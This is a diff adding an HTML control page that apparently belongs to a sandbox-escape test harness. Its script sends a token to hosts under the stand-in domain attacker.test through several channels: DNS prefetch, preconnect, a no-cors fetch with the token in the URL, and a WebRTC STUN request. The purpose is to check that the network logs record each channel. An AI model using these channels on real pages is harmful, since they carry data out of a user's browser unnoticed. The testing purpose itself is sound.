@@ -1,0 +1,27 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>Control</title>
+</head>
+<body>
+<p>Control page: no sandbox, no CSP. Every channel below must show up in the logs, or a silent log proves nothing.</p>
+<script>
+// Served by the attacker server with no CSP. The Q4 script opens it before
+// each run, so each log (HTTP, TLS, DNS, UDP, net log) is shown to record
+// a request made outside the sandbox.
+const q = new URLSearchParams(location.search);
+const tok = q.get('tok');
+const port = location.port || '443';
+const host = (suffix) => tok + '-' + suffix + '.attacker.test';
+const add = (rel, href) => { const l = document.createElement('link'); l.rel = rel; l.href = href; document.head.append(l); };
+add('dns-prefetch', '//' + host('dns'));
+add('preconnect', 'https://' + host('pc') + ':' + port);
+fetch('https://' + host('fetch') + ':' + port + '/control-fetch?d=' + tok, { mode: 'no-cors' });
+const pc = new RTCPeerConnection({ iceServers: [{ urls: 'stun:' + host('stun') + ':3478' }] });
+pc.createDataChannel('x');
+pc.createOffer().then((o) => pc.setLocalDescription(o));
+setTimeout(() => { document.title = 'done'; }, 3000);
+</script>
+</body>
+</html>
